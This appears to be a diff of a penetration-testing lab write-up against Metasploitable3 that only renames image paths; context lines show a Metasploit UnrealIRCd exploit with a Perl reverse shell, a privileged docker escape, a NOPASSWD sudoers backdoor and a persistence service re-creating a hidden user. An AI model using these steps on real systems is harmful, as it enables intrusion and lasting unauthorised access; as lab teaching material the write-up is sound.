@@ -27,11 +27,11 @@ Unreal3.2.8.1
 
 #### Searchsploit: Checking if this vulnerability is publicly available
 
-![](/xti4n/xbook-assets/image%20\(203\).png)
+![](/0x636a/xbook-assets/image%20\(203\).png)
 
 #### **Exploit DB:** Checking if there are available codes for exploits for this vulnerability
 
-![](/xti4n/xbook-assets/image%20\(204\).png)
+![](/0x636a/xbook-assets/image%20\(204\).png)
 
 ## Exploitation
 
@@ -39,29 +39,29 @@ Trying the publicly known exploit from Metasploit
 
 1. On a terminal type `msfdb init`
 
-![The msfdb is already started in my case](/xti4n/xbook-assets/image%20\(151\).png)
+![The msfdb is already started in my case](/0x636a/xbook-assets/image%20\(151\).png)
 
 *The msfdb is already started in my case*
 
 2. Open by typing `msfconsole` and `search unreal ircd`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(152\).png)
+![](/0x636a/xbook-assets/image%20\(152\).png)
 
 3. Select the exploit by typing `use 0`
 
-![](/xti4n/xbook-assets/image%20\(153\).png)
+![](/0x636a/xbook-assets/image%20\(153\).png)
 
 4. Type `show options` so that we can determine the requirement for this exploit
 
-![](/xti4n/xbook-assets/image%20\(154\).png)
+![](/0x636a/xbook-assets/image%20\(154\).png)
 
 5. We don't have a payload yet. We will add one by typing `show payloads`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(155\).png)
+![](/0x636a/xbook-assets/image%20\(155\).png)
 
 6. We will use `payload/cmd/unix/reverse_perl` select this by typing `set payload 8`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(156\).png)
+![](/0x636a/xbook-assets/image%20\(156\).png)
 
 7. Type `show options` again and fill the required parameters
 
@@ -71,15 +71,15 @@ Trying the publicly known exploit from Metasploit
 
    `set RPORT 6697`
 
-![](/xti4n/xbook-assets/image%20\(157\).png)
+![](/0x636a/xbook-assets/image%20\(157\).png)
 
 8. Once the parameters are entered type `exploit`
 
-![](/xti4n/xbook-assets/image%20\(158\).png)
+![](/0x636a/xbook-assets/image%20\(158\).png)
 
 We successfully gained shell access using a publicly known exploit, even though the vulnerability scan didn't reveal any service version. This is very alarming as it indicates that someone could guess hack a service using a publicly known exploit.
 
-![](/xti4n/xbook-assets/image%20\(159\).png)
+![](/0x636a/xbook-assets/image%20\(159\).png)
 
 ## Post Exploitation
 
@@ -89,33 +89,33 @@ Based on the information we got earlier we can attempt utilizing the docker priv
 
 1. To make things comfortable for us type `shell` to gain an interactive shell.
 
-![](/xti4n/xbook-assets/image%20\(42\).png)
+![](/0x636a/xbook-assets/image%20\(42\).png)
 
 2. We will create a privileged docker container where we will mount one root file system folder **/etc** to the **/mnt/etc** folder of the container
 
    `docker run -d --name container -v /etc:/mnt/etc --pid=host --privileged ubuntu sleep infinity`
 
-![](/xti4n/xbook-assets/image%20\(46\).png)
+![](/0x636a/xbook-assets/image%20\(46\).png)
 
 3. Confirm that the container is running by typing `docker ps`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(47\).png)
+![](/0x636a/xbook-assets/image%20\(47\).png)
 
 4. Connect to the docker container and gain a root shell access
 
    `docker exec -it container /bin/bash`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(48\).png)
+![](/0x636a/xbook-assets/image%20\(48\).png)
 
 5. Now we will now add **boba_fett** as one of the **sudoers** on the parent machine via the container
 
    `echo “boba_fett ALL=(ALL:ALL) NOPASSWD:ALL” | tee /mnt/etc/sudoers.d`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(50\).png)
+![](/0x636a/xbook-assets/image%20\(50\).png)
 
 6. Type `exit` and switch to root using `sudo -i` . If your privilege escalation is successful, you should see the user `root@<metasploitable3 hostname>`
 
-![](/xti4n/xbook-assets/image%20\(51\).png)
+![](/0x636a/xbook-assets/image%20\(51\).png)
 
 ### Maintaining access
 
@@ -131,7 +131,7 @@ We can create a user under b0ba_fett and add it to the **sudoers** with the foll
 
 We can see that we were able to perform an SSH access using the **b0ba_fett** user id with sudo access
 
-![](/xti4n/xbook-assets/image%20\(160\).png)
+![](/0x636a/xbook-assets/image%20\(160\).png)
 
 ### Re-creating the user in case of deletion
 
@@ -225,17 +225,17 @@ Start the service
 
    `cat /etc/passwd | grep "b0ba_fett"`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(164\).png)
+![](/0x636a/xbook-assets/image%20\(164\).png)
 
-![](/xti4n/xbook-assets/image%20\(165\).png)
+![](/0x636a/xbook-assets/image%20\(165\).png)
 
 3. From the msfconsole restart the machine by typing `sudo reboot -f`&#x20;
 
-![](/xti4n/xbook-assets/image%20\(166\).png)
+![](/0x636a/xbook-assets/image%20\(166\).png)
 
 4. Once the server is up the service will check and re-create the **b0ba_fett** user if missing. You should be able to ssh again to the target machine
 
-![](/xti4n/xbook-assets/image%20\(167\).png)
+![](/0x636a/xbook-assets/image%20\(167\).png)
 
 ## Clean up and clearing traces
 
@@ -360,7 +360,7 @@ After a successful penetration test, we need to restore the system to the state 
 
 After performing a successful penetration test, we can create a sample report that we can send to a client on this case to our imaginary client **Metasploitable 3**
 
-[Penetration Testing Report - Metasploitable3.pdf](/xti4n/xbook-assets/Penetration%20Testing%20Report%20-%20Metasploitable3.pdf)
+[Penetration Testing Report - Metasploitable3.pdf](/0x636a/xbook-assets/Penetration%20Testing%20Report%20-%20Metasploitable3.pdf)
 
 ## Summary
 
